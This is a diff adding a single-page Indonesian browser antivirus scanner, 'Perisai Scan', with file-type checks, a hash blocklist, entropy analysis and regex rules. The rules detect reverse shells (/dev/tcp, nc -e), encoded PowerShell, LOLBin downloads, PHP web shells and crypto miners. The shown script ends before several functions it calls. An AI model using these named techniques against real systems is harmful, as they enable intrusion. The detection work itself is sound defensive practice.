@@ -1,0 +1,509 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Perisai Scan</title>
+<meta name="claude:search" content="Pemindai antivirus berbasis web. Tempel URL, hash, atau isi skrip dan hasil deteksi muncul langsung, atau seret file untuk diperiksa di browser tanpa unggah. Ada tombol buka laporan VirusTotal untuk tiap hash dan URL, dan daftar tautan pemindai endpoint serta EDR. Mirip scanner malware ringan atau pengecek phishing.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+/* Layout: satu kolom sempit, ringkasan di atas, kartu hasil per file di bawah */
+:root{--bg:#eef2f4;--surface:#fff;--ink:#13202a;--muted:#566877;--line:#d5dde3;--accent:#0b6e75;--accent-ink:#fff;--ok:#1a7f4b;--warn:#a86400;--bad:#c42b2b;--tint:#e4f1f2;
+--font:'IBM Plex Sans',system-ui,sans-serif;--mono:'IBM Plex Mono',ui-monospace,monospace}
+@media (prefers-color-scheme:dark){:root:not([data-theme="light"]){--bg:#0e1519;--surface:#161f25;--ink:#e5edf2;--muted:#94a6b3;--line:#27343c;--accent:#4cc3cc;--accent-ink:#0a1417;--ok:#4cc38a;--warn:#e3a43c;--bad:#f27070;--tint:#13292d;color-scheme:dark}}
+:root[data-theme="dark"]{--bg:#0e1519;--surface:#161f25;--ink:#e5edf2;--muted:#94a6b3;--line:#27343c;--accent:#4cc3cc;--accent-ink:#0a1417;--ok:#4cc38a;--warn:#e3a43c;--bad:#f27070;--tint:#13292d;color-scheme:dark}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.55 var(--font)}
+h1,h2,h3{text-wrap:balance;margin:0}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+<style>
+.wrap{max-width:880px;margin:0 auto;padding:28px 16px 64px;display:flex;flex-direction:column;gap:20px}
+.top{display:flex;align-items:center;gap:14px}
+.logo{width:44px;height:44px;flex:none;color:var(--accent)}
+.top h1{font-size:26px;font-weight:600;letter-spacing:-.01em}
+.top p{margin:2px 0 0;color:var(--muted);font-size:14px}
+.tabs{display:flex;gap:4px;border-bottom:1px solid var(--line)}
+.tab{font:500 15px var(--font);background:none;border:0;border-bottom:3px solid transparent;color:var(--muted);padding:10px 14px;cursor:pointer;margin-bottom:-1px}
+.tab[aria-selected="true"]{color:var(--ink);border-bottom-color:var(--accent)}
+.tab:hover{color:var(--ink)}
+:focus-visible{outline:3px solid var(--accent);outline-offset:2px}
+</style>
+<main class="wrap">
+  <header class="top">
+    <svg class="logo" viewBox="0 0 48 48" fill="none" aria-hidden="true"><path d="M24 4 7 10v12c0 11 7 18 17 22 10-4 17-11 17-22V10L24 4Z" fill="currentColor" opacity=".14" stroke="currentColor" stroke-width="2.5" stroke-linejoin="round"/><path d="m16 24 6 6 11-12" stroke="currentColor" stroke-width="3.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
+    <div><h1>Perisai Scan</h1><p>Pemindai file, URL, dan hash yang berjalan di browser Anda. Isi file tidak diunggah ke mana pun.</p></div>
+  </header>
+
+
+<section id="pane-file">
+<style>
+.drop{display:flex;flex-direction:column;align-items:center;gap:6px;text-align:center;padding:34px 20px;border:2px dashed var(--line);border-radius:12px;background:var(--surface);cursor:pointer;transition:border-color .15s,background .15s}
+.drop:hover,.drop.over{border-color:var(--accent);background:var(--tint)}
+.drop input{position:absolute;opacity:0;width:1px;height:1px}
+.drop:focus-within{outline:3px solid var(--accent);outline-offset:2px}
+.drop strong{font-size:18px;font-weight:600}
+.drop span{color:var(--muted);font-size:14px}
+.drop svg{width:34px;height:34px;color:var(--accent)}
+.row{display:flex;flex-wrap:wrap;gap:8px;align-items:center}
+.btn{font:500 14px var(--font);padding:8px 14px;border-radius:8px;border:1px solid var(--line);background:var(--surface);color:var(--ink);cursor:pointer}
+.btn:hover{border-color:var(--accent)}
+.btn.primary{background:var(--accent);border-color:var(--accent);color:var(--accent-ink)}
+.hint{color:var(--muted);font-size:13px}
+.tiles{display:grid;grid-template-columns:repeat(4,1fr);gap:10px}
+.tile{background:var(--surface);border:1px solid var(--line);border-radius:10px;padding:12px 14px}
+.tile b{display:block;font:500 26px var(--mono);font-variant-numeric:tabular-nums}
+.tile span{font-size:13px;color:var(--muted)}
+.tile.ok b{color:var(--ok)}.tile.warn b{color:var(--warn)}.tile.bad b{color:var(--bad)}
+@media (max-width:560px){.tiles{grid-template-columns:repeat(2,1fr)}}
+</style>
+  <div style="display:flex;flex-direction:column;gap:14px">
+    <div class="quick">
+      <style>
+        .quick{background:var(--surface);border:1px solid var(--line);border-radius:12px;padding:14px 16px;display:flex;flex-direction:column;gap:10px}
+        .quick label{font-weight:600}
+        .quick textarea{width:100%;min-height:64px;font:14px/1.5 var(--mono);padding:10px 12px;border-radius:8px;border:1px solid var(--line);background:var(--bg);color:var(--ink);resize:vertical}
+        .ext{display:flex;gap:14px;flex-wrap:wrap;font-size:14px}
+        .ext a{color:var(--accent)}
+      </style>
+      <label for="quick-in">Deteksi langsung</label>
+      <textarea id="quick-in" spellcheck="false" autocomplete="off" placeholder="Tempel URL, domain, hash file (MD5, SHA-1, SHA-256), atau isi skrip. Hasil muncul otomatis."></textarea>
+      <div class="hint">Atau tekan Ctrl+V di mana saja pada halaman ini untuk menempel file dari klipboard.</div>
+      <div id="quick" aria-live="polite"></div>
+    </div>
+    <label class="drop" id="drop" for="file">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 16V4m0 0L7 9m5-5 5 5"/><path d="M4 16v3a1 1 0 0 0 1 1h14a1 1 0 0 0 1-1v-3"/></svg>
+      <strong>Seret file ke sini, atau klik untuk memilih</strong>
+      <span>Bisa beberapa file sekaligus. Maksimal 100 MB per file.</span>
+      <input type="file" id="file" multiple>
+    </label>
+    <div class="row">
+      <span class="hint">Coba tanpa risiko:</span>
+      <button class="btn" id="demo-eicar" type="button">Contoh file uji EICAR</button>
+      <button class="btn" id="demo-script" type="button">Contoh skrip mencurigakan</button>
+    </div>
+    <div class="tiles" id="tiles" hidden>
+      <div class="tile"><b id="n-all">0</b><span>Dipindai</span></div>
+      <div class="tile ok"><b id="n-ok">0</b><span>Tidak ada indikasi</span></div>
+      <div class="tile warn"><b id="n-warn">0</b><span>Mencurigakan</span></div>
+      <div class="tile bad"><b id="n-bad">0</b><span>Berbahaya</span></div>
+    </div>
+    <div id="results" style="display:flex;flex-direction:column;gap:12px" aria-live="polite"></div>
+
+    <details class="bl">
+      <style>
+        .bl{background:var(--surface);border:1px solid var(--line);border-radius:10px;padding:12px 14px}
+        .bl summary{cursor:pointer;font-weight:500}
+        .bl textarea{width:100%;min-height:90px;margin-top:10px;font:13px/1.5 var(--mono);background:var(--bg);color:var(--ink);border:1px solid var(--line);border-radius:8px;padding:8px;resize:vertical}
+      </style>
+      <summary>Daftar hash terlarang milik Anda (<span id="blcount">0</span>)</summary>
+      <p class="hint" style="margin:8px 0 0">Tempel hash SHA-256 file yang sudah Anda ketahui berbahaya, satu per baris. File dengan hash yang sama langsung ditandai kritis. Tersimpan hanya di browser ini.</p>
+      <textarea id="bl" spellcheck="false" placeholder="64 karakter heksadesimal per baris"></textarea>
+    </details>
+  </div>
+</section>
+
+<section>
+<style>
+.tools h2{font-size:17px;font-weight:600;margin-bottom:4px}
+.tools p{margin:0 0 12px;color:var(--muted);font-size:14px}
+.tgrid{display:grid;grid-template-columns:repeat(auto-fill,minmax(250px,1fr));gap:10px}
+.tool{display:flex;flex-direction:column;gap:4px;background:var(--surface);border:1px solid var(--line);border-radius:10px;padding:12px 14px;color:var(--ink);text-decoration:none;font-size:14px}
+.tool:hover{border-color:var(--accent)}
+.tool b{font-weight:600;font-size:15px}
+.tool span{color:var(--muted)}
+.tool .tag{font:600 11px var(--font);text-transform:uppercase;letter-spacing:.04em;color:var(--accent)}
+</style>
+  <div class="tools">
+    <h2>Pemindai endpoint</h2>
+    <p>Halaman ini tidak bisa memantau komputer Anda, jadi gunakan alat berikut untuk memeriksa perangkat itu sendiri. Unduh hanya dari situs resminya, lewat tautan ini atau dengan mengetik alamatnya sendiri.</p>
+    <div class="tgrid"><a class="tool" target="_blank" rel="noopener" href="https://learn.microsoft.com/en-us/defender-endpoint/safety-scanner-download"><span class="tag">Pemindai sekali jalan</span><b>Microsoft Safety Scanner</b><span>Pemindai gratis dari Microsoft untuk Windows. Diunduh, dijalankan sekali, lalu kedaluwarsa dalam 10 hari.</span></a><a class="tool" target="_blank" rel="noopener" href="https://www.eset.com/int/home/online-scanner/"><span class="tag">Pemindai sekali jalan</span><b>ESET Online Scanner</b><span>Pemindai gratis untuk membersihkan malware dari komputer, tanpa perlu menjadi antivirus utama.</span></a><a class="tool" target="_blank" rel="noopener" href="https://www.malwarebytes.com"><span class="tag">Pemindai sekali jalan</span><b>Malwarebytes</b><span>Pemindai malware dan adware populer. Versi gratis memindai manual.</span></a><a class="tool" target="_blank" rel="noopener" href="https://www.clamav.net"><span class="tag">Open source</span><b>ClamAV</b><span>Mesin antivirus open source untuk Windows, macOS, dan Linux, berjalan dari baris perintah.</span></a><a class="tool" target="_blank" rel="noopener" href="https://learn.microsoft.com/en-us/sysinternals/"><span class="tag">Penyelidikan</span><b>Sysinternals</b><span>Process Explorer dan Autoruns dari Microsoft, untuk melihat proses dan program yang jalan otomatis.</span></a><a class="tool" target="_blank" rel="noopener" href="https://wazuh.com"><span class="tag">EDR open source</span><b>Wazuh</b><span>Agen di perangkat dan dasbor web di server Anda. Gratis, mencakup fungsi EDR dan SIEM.</span></a><a class="tool" target="_blank" rel="noopener" href="https://docs.velociraptor.app"><span class="tag">EDR open source</span><b>Velociraptor</b><span>Pemantauan dan penyelidikan insiden endpoint dengan antarmuka web.</span></a><a class="tool" target="_blank" rel="noopener" href="https://osquery.io"><span class="tag">EDR open source</span><b>osquery</b><span>Mengubah perangkat menjadi tabel SQL untuk menanyakan proses, port, dan program terpasang.</span></a><a class="tool" target="_blank" rel="noopener" href="https://limacharlie.io"><span class="tag">EDR cloud</span><b>LimaCharlie</b><span>Platform EDR berbasis cloud dengan kuota gratis untuk beberapa perangkat.</span></a><a class="tool" target="_blank" rel="noopener" href="https://www.microsoft.com/en-us/security/business/endpoint-security/microsoft-defender-endpoint"><span class="tag">EDR cloud</span><b>Microsoft Defender for Endpoint</b><span>EDR bawaan ekosistem Windows, dikelola lewat portal web.</span></a></div>
+  </div>
+</section>
+
+<section>
+<style>
+.card{background:var(--surface);border:1px solid var(--line);border-left:5px solid var(--line);border-radius:10px;padding:14px 16px;display:flex;flex-direction:column;gap:12px}
+.card.ok{border-left-color:var(--ok)}.card.warn{border-left-color:var(--warn)}.card.bad{border-left-color:var(--bad)}.card.unk{border-left-color:var(--accent)}
+.chead{display:flex;gap:10px;align-items:flex-start;justify-content:space-between;flex-wrap:wrap}
+.cname{font-weight:600;overflow-wrap:anywhere}
+.cmeta{font-size:13px;color:var(--muted)}
+.pill{font:600 12px var(--font);padding:4px 10px;border-radius:99px;white-space:nowrap;border:1px solid currentColor}
+.pill.ok{color:var(--ok)}.pill.warn{color:var(--warn)}.pill.bad{color:var(--bad)}.pill.wait,.pill.unk{color:var(--muted)}
+.find{list-style:none;margin:0;padding:0;display:flex;flex-direction:column;gap:8px}
+.find li{display:grid;grid-template-columns:64px 1fr;gap:10px;font-size:14px}
+.sev{font:600 11px var(--font);text-transform:uppercase;letter-spacing:.04em;padding:2px 0;text-align:center;border-radius:5px;align-self:start;margin-top:2px;background:var(--bg);color:var(--muted)}
+.sev.low{color:var(--ink)}.sev.medium{background:var(--warn);color:#fff}.sev.high{background:var(--bad);color:#fff}.sev.critical{background:#7a0c2e;color:#fff}
+.find b{font-weight:600}.find span{display:block;color:var(--muted)}
+.hashes{display:flex;flex-direction:column;gap:6px;font:12.5px var(--mono);border-top:1px solid var(--line);padding-top:10px}
+.hashes div{display:flex;gap:8px;align-items:center;flex-wrap:wrap}
+.hashes code{overflow-wrap:anywhere;flex:1 1 260px}
+.hashes em{font-style:normal;color:var(--muted);width:56px}
+.mini{font:500 12px var(--font);padding:3px 8px;border-radius:6px;border:1px solid var(--line);background:var(--bg);color:var(--ink);cursor:pointer;text-decoration:none}
+.mini:hover{border-color:var(--accent)}
+.about{font-size:14px;color:var(--muted);display:grid;grid-template-columns:1fr 1fr;gap:16px 28px;border-top:1px solid var(--line);padding-top:20px}
+.about h2{font-size:15px;color:var(--ink);margin-bottom:6px}
+.about ul{margin:0;padding-left:18px}
+@media (max-width:640px){.about{grid-template-columns:1fr}}
+</style>
+  <div class="about">
+    <div>
+      <h2>Yang diperiksa</h2>
+      <ul>
+        <li>Hash SHA-256 dan SHA-1, dicocokkan dengan daftar Anda</li>
+        <li>Jenis file asli dari byte awal, dibandingkan dengan ekstensinya</li>
+        <li>Ekstensi ganda seperti <code>faktur.pdf.exe</code></li>
+        <li>Pola skrip berbahaya, makro Office, dan JavaScript di PDF</li>
+        <li>Isi arsip ZIP, APK, dan DOCX tanpa mengekstraknya</li>
+        <li>Entropi tinggi yang menandakan file terkemas</li>
+      </ul>
+    </div>
+    <div>
+      <h2>Batasannya</h2>
+      <ul>
+        <li>Ini pemindai heuristik, bukan pengganti antivirus lengkap di perangkat Anda.</li>
+        <li>Tidak ada database ribuan signature dan tidak ada perlindungan real-time.</li>
+        <li>Arsip berpassword tidak bisa dibuka isinya.</li>
+        <li>Hasil "tidak ada indikasi" bukan jaminan aman. Untuk file penting, buka laporan VirusTotal dari tombol di tiap kartu. Halaman ini tidak bisa memanggil API VirusTotal langsung, jadi laporannya terbuka di tab baru.</li>
+      </ul>
+    </div>
+  </div>
+</section>
+</main>
+
+<script>
+"use strict";
+const $=s=>document.querySelector(s);
+const esc=s=>String(s).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+const SEV={info:{n:'Info',p:0},low:{n:'Rendah',p:5},medium:{n:'Sedang',p:20},high:{n:'Tinggi',p:50},critical:{n:'Kritis',p:100}};
+const fmt=b=>b<1024?b+' B':b<1048576?(b/1024).toFixed(1)+' KB':(b/1048576).toFixed(1)+' MB';
+const hex=buf=>[...new Uint8Array(buf)].map(b=>b.toString(16).padStart(2,'0')).join('');
+const MAX=100*1048576;
+
+/* ---------- daftar hash pengguna ---------- */
+let blocklist=new Set();
+function parseBL(){
+  blocklist=new Set($('#bl').value.split(/\s+/).map(s=>s.trim().toLowerCase()).filter(s=>/^[a-f0-9]{64}$/.test(s)));
+  $('#blcount').textContent=blocklist.size;
+}
+try{$('#bl').value=localStorage.getItem('perisai-bl')||'';}catch(e){}
+parseBL();
+$('#bl').addEventListener('input',()=>{parseBL();try{localStorage.setItem('perisai-bl',$('#bl').value);}catch(e){}});
+
+/* ---------- deteksi tipe file ---------- */
+function detect(u){
+  const m=(...a)=>a.every((v,i)=>u[i]===v);
+  if(m(0x4d,0x5a))return['pe','Program Windows (EXE/DLL)'];
+  if(m(0x7f,0x45,0x4c,0x46))return['elf','Program Linux (ELF)'];
+  if(m(0x25,0x50,0x44,0x46))return['pdf','Dokumen PDF'];
+  if(m(0x50,0x4b,3,4)||m(0x50,0x4b,5,6))return['zip','Arsip ZIP / Office / JAR / APK'];
+  if(m(0xd0,0xcf,0x11,0xe0))return['ole','Dokumen Office lama (OLE)'];
+  if(m(0x89,0x50,0x4e,0x47))return['png','Gambar PNG'];
+  if(m(0xff,0xd8,0xff))return['jpg','Gambar JPEG'];
+  if(m(0x47,0x49,0x46,0x38))return['gif','Gambar GIF'];
+  if(m(0x52,0x61,0x72,0x21))return['rar','Arsip RAR'];
+  if(m(0x37,0x7a,0xbc,0xaf))return['7z','Arsip 7-Zip'];
+  if(m(0x1f,0x8b))return['gz','Arsip GZIP'];
+  if(m(0xca,0xfe,0xba,0xbe))return['java','Java class atau biner Mach-O'];
+  if(m(0x4c,0,0,0,1,0x14,2,0))return['lnk','Pintasan Windows (LNK)'];
+  if(m(0x23,0x21))return['text','Skrip dengan shebang'];
+  if(u.length>8&&u[4]===0x66&&u[5]===0x74&&u[6]===0x79&&u[7]===0x70)return['mp4','Video MP4'];
+  let bin=0;const n=Math.min(u.length,1024);
+  for(let i=0;i<n;i++){const c=u[i];if(c<9||(c>13&&c<32&&c!==27))bin++;}
+  if(n&&bin/n<0.02)return['text','Teks atau skrip'];
+  if(u[0]===0xff&&u[1]===0xfe||u[0]===0xfe&&u[1]===0xff)return['text','Teks UTF-16'];
+  return['unknown','Data biner tidak dikenal'];
+}
+const EXTKIND={jpg:'jpg',jpeg:'jpg',png:'png',gif:'gif',pdf:'pdf',zip:'zip',docx:'zip',xlsx:'zip',pptx:'zip',jar:'zip',apk:'zip',doc:'ole',xls:'ole',ppt:'ole',msi:'ole',rar:'rar','7z':'7z',gz:'gz',exe:'pe',dll:'pe',scr:'pe',sys:'pe',cpl:'pe',mp4:'mp4'};
+const RUNNABLE=['exe','scr','com','pif','bat','cmd','ps1','vbs','vbe','js','jse','wsf','wsh','hta','msi','jar','lnk','reg','dll','cpl','apk','sh'];
+const DOCEXT='pdf|docx?|xlsx?|pptx?|jpe?g|png|gif|txt|zip|rar|mp4|mp3';
+const DBLEXT=new RegExp('\\.('+DOCEXT+')\\s*\\.(exe|scr|bat|cmd|js|jse|vbs|vbe|ps1|lnk|com|pif|hta|jar|apk)$','i');
+
+function entropy(u){
+  const c=new Uint32Array(256);
+  for(let i=0;i<u.length;i++)c[u[i]]++;
+  let e=0;
+  for(let i=0;i<256;i++){if(c[i]){const p=c[i]/u.length;e-=p*Math.log2(p);}}
+  return e;
+}
+
+function zipInfo(buf){
+  const u=new Uint8Array(buf),dv=new DataView(buf);
+  if(u.length<22)return null;
+  let eo=-1;const min=Math.max(0,u.length-65600);
+  for(let i=u.length-22;i>=min;i--){if(dv.getUint32(i,true)===0x06054b50){eo=i;break;}}
+  if(eo<0)return null;
+  const n=dv.getUint16(eo+10,true);let p=dv.getUint32(eo+16,true);
+  const names=[];let enc=0;const td=new TextDecoder('utf-8');
+  for(let k=0;k<n&&k<20000;k++){
+    if(p+46>u.length||dv.getUint32(p,true)!==0x02014b50)break;
+    const fl=dv.getUint16(p+8,true),nl=dv.getUint16(p+28,true),el=dv.getUint16(p+30,true),cl=dv.getUint16(p+32,true);
+    names.push(td.decode(u.subarray(p+46,p+46+nl)));
+    if(fl&1)enc++;
+    p+=46+nl+el+cl;
+  }
+  return{names,total:n,enc};
+}
+
+/* ---------- aturan pola teks ---------- */
+/* g: all = semua file, pdf, pe, office (ole/zip), nomedia = bukan gambar/arsip terkompresi */
+const RULES=[
+ {id:'eicar',g:'all',sev:'critical',t:'File uji antivirus EICAR',d:'Berisi tanda tangan EICAR. Ini file uji standar yang tidak berbahaya, dibuat agar semua antivirus bereaksi.',re:/EICAR-STANDARD-ANTIVIRUS-TEST-FILE/},
+ {id:'psenc',g:'nomedia',sev:'high',t:'PowerShell dengan perintah terenkripsi',d:'Perintah PowerShell berbasis Base64 yang sering dipakai untuk menyembunyikan muatan.',re:/powershell(\.exe)?\s[^\n]{0,120}-(enc|encodedcommand|ec)\s/i},
+ {id:'iex',g:'nomedia',sev:'medium',t:'Eksekusi kode dinamis (Invoke-Expression)',d:'Menjalankan teks sebagai kode, pola umum pada skrip pengunduh.',re:/invoke-expression|\biex\s*[\(\s]/i},
+ {id:'dl',g:'nomedia',sev:'medium',t:'Mengunduh file dari internet lewat skrip',d:'Ditemukan pemanggilan seperti DownloadString, DownloadFile, atau Invoke-WebRequest.',re:/downloadstring|downloadfile|invoke-webrequest|net\.webclient|urldownloadtofile/i},
+ {id:'evalatob',g:'nomedia',sev:'high',t:'JavaScript diobfuscasi dan dieksekusi',d:'eval() dipanggil pada hasil decode (atob, unescape, fromCharCode).',re:/eval\s*\(\s*(atob|unescape|String\.fromCharCode)/i},
+ {id:'wsh',g:'nomedia',sev:'medium',t:'Mengakses shell Windows lewat skrip',d:'WScript.Shell, Shell.Application, atau Scripting.FileSystemObject dapat menjalankan program dan mengubah file.',re:/wscript\.shell|shell\.application|scripting\.filesystemobject/i},
+ {id:'lolbin',g:'nomedia',sev:'high',t:'Penyalahgunaan alat bawaan Windows',d:'certutil, bitsadmin, regsvr32, mshta, atau rundll32 dipakai untuk mengunduh atau menjalankan kode jarak jauh.',re:/certutil[^\n]{0,60}-urlcache|bitsadmin[^\n]{0,60}\/transfer|regsvr32[^\n]{0,80}\/i:\s*https?|mshta\s+(https?|vbscript)|rundll32[^\n]{0,60}javascript/i},
+ {id:'cmdc',g:'nomedia',sev:'low',t:'Menjalankan perintah cmd',d:'Ditemukan "cmd /c". Wajar di skrip administrasi, tetapi dipakai juga oleh malware.',re:/cmd(\.exe)?\s*\/c\s/i},
+ {id:'b64',g:'nomedia',sev:'low',t:'Decode Base64 di dalam kode',d:'Memuat data tersembunyi yang di-decode saat dijalankan.',re:/frombase64string|base64_decode\s*\(/i},
+ {id:'revshell',g:'nomedia',sev:'high',t:'Pola reverse shell',d:'Membuka koneksi balik ke penyerang, misalnya lewat /dev/tcp atau nc -e.',re:/\/dev\/tcp\/|\bnc(\.exe)?\s+-e\s|bash\s+-i\s*>&/i},
+ {id:'webshell',g:'nomedia',sev:'high',t:'Pola web shell PHP',d:'Kode PHP menjalankan perintah dari input yang dikirim pengunjung.',re:/eval\s*\(\s*\$_(post|get|request|cookie)|(shell_exec|passthru|system|exec)\s*\(\s*\$_(post|get|request)/i},
+ {id:'miner',g:'nomedia',sev:'high',t:'Penambang kripto',d:'Ditemukan penanda penambang seperti stratum, xmrig, atau coinhive.',re:/stratum\+tcp:\/\/|xmrig|coinhive/i},
+ {id:'ransom',g:'nomedia',sev:'high',t:'Teks mirip catatan ransomware',d:'Berisi kalimat yang mengabarkan file terenkripsi dan meminta pembayaran.',re:/your (files|data) (have been|are|were) (encrypted|locked)|decrypt your files|pay[^\n]{0,40}bitcoin/i},
+ {id:'ipurl',g:'nomedia',sev:'low',t:'Tautan ke alamat IP langsung',d:'Domain asli jarang dipakai untuk layanan resmi. Periksa tujuannya.',re:/https?:\/\/\d{1,3}(\.\d{1,3}){3}[:\/]/i},
+ {id:'macro',g:'office',sev:'medium',t:'Makro VBA terdeteksi',d:'Dokumen berisi proyek makro. Makro adalah jalur infeksi paling umum lewat lampiran Office.',re:/vbaproject\.bin|_vba_project|\bvba\s*project/i},
+ {id:'autoexec',g:'office',sev:'high',t:'Makro berjalan otomatis',d:'Ada prosedur AutoOpen atau Document_Open yang jalan begitu dokumen dibuka.',re:/auto_?open|document_open|workbook_open/i},
+ {id:'pdfjs',g:'pdf',sev:'medium',t:'JavaScript di dalam PDF',d:'PDF biasa jarang memerlukan skrip. Ini sering dipakai untuk eksploitasi.',re:/\/(javascript|js)\s*[\(<\/\[]/i},
+ {id:'pdfopen',g:'pdf',sev:'low',t:'PDF menjalankan aksi saat dibuka',d:'Ada entri /OpenAction.',re:/\/openaction/i},
+ {id:'pdflaunch',g:'pdf',sev:'high',t:'PDF meluncurkan program',d:'Ada entri /Launch yang dapat memanggil program di komputer.',re:/\/launch\b/i},
+ {id:'pdfemb',g:'pdf',sev:'low',t:'PDF membawa file tertanam',d:'Ada lampiran di dalam PDF.',re:/\/embeddedfile/i},
+];
+const PE_APIS=['VirtualAllocEx','WriteProcessMemory','CreateRemoteThread','SetWindowsHookEx','GetAsyncKeyState','IsDebuggerPresent','URLDownloadToFile','AdjustTokenPrivileges'];
+
+/* ---------- pemindaian file ---------- */
+async function scanFile(file){
+  const f=[];const add=(sev,t,d)=>f.push({sev,t,d});
+  const name=file.name;
+  const ext=((name.match(/\.([^.]+)$/)||[])[1]||'').toLowerCase();
+  if(file.size>MAX){
+    add('info','File terlalu besar','Batas pemindaian adalah 100 MB. File ini tidak dibaca.');
+    return finish(file,f,null,null,'-');
+  }
+  const buf=await file.arrayBuffer();const u=new Uint8Array(buf);
+  if(!u.length){add('info','File kosong','Tidak ada isi untuk dipindai.');return finish(file,f,'','','Kosong');}
+  const [d256,d1]=await Promise.all([crypto.subtle.digest('SHA-256',buf),crypto.subtle.digest('SHA-1',buf)]);
+  const h256=hex(d256),h1=hex(d1);
+  const [kind,label]=detect(u);
+
+  if(blocklist.has(h256))add('critical','Cocok dengan daftar hash terlarang Anda','Hash SHA-256 file ini ada di daftar yang Anda simpan.');
+
+  /* nama file */
+  if(DBLEXT.test(name))add('high','Ekstensi ganda menyesatkan','Nama tampak seperti dokumen, padahal ujungnya adalah file yang bisa dijalankan.');
+  if(/[\u202e\u202d]/.test(name))add('high','Karakter pembalik arah di nama file','Dipakai untuk menyamarkan ekstensi asli.');
+  if(/\s{5,}\.\w+$/.test(name))add('medium','Spasi panjang sebelum ekstensi','Dipakai agar ekstensi asli tidak terlihat.');
+  if(RUNNABLE.includes(ext))add('low','Jenis file dapat dijalankan (.'+ext+')','Jalankan hanya jika Anda tahu persis dari mana file ini berasal.');
+
+  /* tipe asli vs ekstensi */
+  const exp=EXTKIND[ext];
+  const isExec=['pe','elf','lnk','java'].includes(kind);
+  if(isExec&&!['exe','dll','scr','sys','cpl','com','pif','lnk','so','bin','class'].includes(ext)&&ext!==''){
+    add('high','Program yang menyamar sebagai .'+ext,'Isi sebenarnya adalah '+label+', bukan jenis yang ditunjukkan ekstensinya.');
+  }else if(exp&&exp!==kind&&!(kind==='unknown'&&exp==='mp4')){
+    add(['zip','ole','pdf','rar','7z'].includes(kind)?'medium':'low','Ekstensi tidak cocok dengan isi','Ekstensi .'+ext+' tetapi isinya terdeteksi sebagai '+label+'.');
+  }
+
+  /* isi teks */
+  const compressed=['png','jpg','gif','mp4','gz','7z','rar'].includes(kind);
+  const slice=u.subarray(0,Math.min(u.length,8*1048576));
+  let txt=new TextDecoder('latin1').decode(slice);
+  if(kind!=='pe'){
+    let z=0;const n=Math.min(slice.length,4096);
+    for(let i=0;i<n;i++)if(slice[i]===0)z++;
+    if(z/n>0.2)txt=txt.replace(/\0/g,'');
+  }
+  const office=kind==='ole'||kind==='zip';
+  for(const r of RULES){
+    if(compressed&&r.id!=='eicar')continue;
+    if(r.g==='pdf'&&kind!=='pdf')continue;
+    if(r.g==='office'&&!office)continue;
+    if(r.g==='nomedia'&&(kind==='pdf'))continue;
+    if(r.re.test(txt))add(r.sev,r.t,r.d);
+  }
+  if(!compressed&&kind!=='pe'&&txt.includes('This program cannot be run in DOS mode'))
+    add('high','Program Windows tersembunyi di dalam file','Ditemukan header EXE di tengah file yang bukan program. Teknik umum untuk membawa muatan berbahaya.');
+
+  /* PE */
+  if(kind==='pe'){
+    const found=PE_APIS.filter(a=>txt.includes(a));
+    const inj=found.filter(a=>['VirtualAllocEx','WriteProcessMemory','CreateRemoteThread'].includes(a));
+    if(inj.length>=2)add('high','Pola penyuntikan proses','Memakai '+inj.join(', ')+', kombinasi yang dipakai untuk menyusup ke program lain.');
+    const other=found.filter(a=>!inj.includes(a));
+    if(other.length)add('low','Memanggil fungsi sistem sensitif',other.join(', ')+'. Aplikasi sah juga bisa memakainya.');
+  }
+
+  /* arsip */
+  if(kind==='zip'){
+    const z=zipInfo(buf);
+    if(z){
+      const bad=z.names.filter(n=>/\.(exe|scr|bat|cmd|vbs|vbe|js|jse|ps1|hta|lnk|com|pif|msi|jar|dll)$/i.test(n)&&!/\/$/.test(n));
+      const dbl=z.names.filter(n=>DBLEXT.test(n));
+      if(dbl.length)add('high','Ekstensi ganda di dalam arsip','Contoh: '+dbl.slice(0,3).join(', '));
+      const isOffice=z.names.some(n=>/^(word|xl|ppt)\//.test(n));
+      const isApk=z.names.includes('AndroidManifest.xml');
+      const isJar=z.names.includes('META-INF/MANIFEST.MF')&&!isApk;
+      if(bad.length&&!isApk&&!isJar&&!isOffice)add('medium','Arsip berisi file yang dapat dijalankan',bad.length+' file, misalnya '+bad.slice(0,3).join(', ')+'.');
+      if(isOffice&&bad.length)add('high','Dokumen Office membawa file program',bad.slice(0,3).join(', '));
+      if(z.names.some(n=>/(^|\/)\.\.(\/|\\)/.test(n)))add('high','Jalur keluar folder di dalam arsip','Ada entri dengan "../" yang bisa menimpa file di luar folder tujuan.');
+      if(z.enc)add('low','Arsip dilindungi password','Isi '+z.enc+' entri tidak bisa dibaca. Penyerang sering memakai ini untuk lolos dari pemindai.');
+      if(z.total>10000)add('low','Jumlah entri sangat besar','Ada '+z.total+' entri. Bisa jadi bom arsip.');
+      if(isApk)add('info','Aplikasi Android (APK)','Pasang hanya dari sumber resmi. Pemindai ini tidak membuka isi kode aplikasinya.');
+      add('info','Isi arsip dibaca','Ada '+z.total+' entri.');
+    }
+  }
+
+  /* entropi */
+  if(!compressed&&kind!=='zip'&&kind!=='pdf'){
+    const ent=entropy(u.subarray(0,Math.min(u.length,1048576)));
+    if(kind==='pe'&&ent>7.2)add('medium','File terkemas atau terenkripsi','Entropi '+ent.toFixed(2)+' dari 8. Packer dipakai malware untuk menyembunyikan kode, tetapi juga oleh sebagian software sah.');
+    else if(kind==='unknown'&&ent>7.6&&u.length>2048)add('low','Data terenkripsi atau terkompresi tidak dikenal','Entropi '+ent.toFixed(2)+' dari 8.');
+    else if(kind==='text'&&ent>5.6&&u.length>2000)add('low','Teks sangat acak','Entropi '+ent.toFixed(2)+'. Skrip yang diobfuscasi biasanya setinggi ini.');
+  }
+  return finish(file,f,h256,h1,label);
+}
+
